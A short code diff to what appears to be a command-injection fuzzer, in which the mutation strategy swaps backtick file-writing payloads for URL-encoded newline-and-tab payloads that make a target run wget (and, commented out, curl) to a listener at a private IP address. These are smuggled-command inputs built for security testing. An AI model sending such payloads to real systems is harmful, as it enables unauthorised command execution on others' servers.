@@ -24,8 +24,11 @@ class MutationStrategy:
 
     def inject_mutator(self, map_id):
         res = []
-        res.append(f"`touch /tmp/{map_id}`".encode())
-        res.append(f"`echo {map_id} > /tmp/{map_id}`".encode())
+        # res.append(f"`touch /tmp/{map_id}`".encode())
+        # res.append(f"`echo {map_id} > /tmp/{map_id}`".encode())
+        res.append(f"%0awget%09http://192.168.0.226:8081/?id={map_id}%0a".encode())
+        # res.append(f"%0acurl%09http://192.168.0.226:8081/?id={map_id}%0a".encode())
+
 
         return res
 
